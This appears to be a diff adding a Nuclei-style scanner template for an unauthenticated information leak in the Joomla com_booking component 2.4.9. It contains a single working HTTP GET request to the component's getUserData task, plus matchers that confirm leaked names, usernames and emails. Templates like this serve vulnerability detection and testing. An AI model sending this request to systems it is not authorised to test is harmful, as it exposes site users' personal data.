@@ -1,0 +1,43 @@
+id: joomla-com-booking-component
+name: Joomla! com_booking component 2.4.9 - Information Leak
+author: r3Y3r53
+severity: high
+description: Joomla! com_booking component suffers from Information leak vulnerability in which sensitive or confidential data is unintentionally exposed or made accessible to unauthorized individuals or systems.
+tags:
+- joomla
+- info-leak
+- unauth
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51595
+- http://www.artio.net/downloads/joomla/book-it/book-it-2-free/download
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /index.php?option=com_booking&controller=customer&task=getUserData&id=123 HTTP/1.1
+
+
+    '
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"name":'
+    - '"username":'
+    - '"email":'
+  - type: regex
+    regex:
+    - (?-ms:^{.*}$)
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
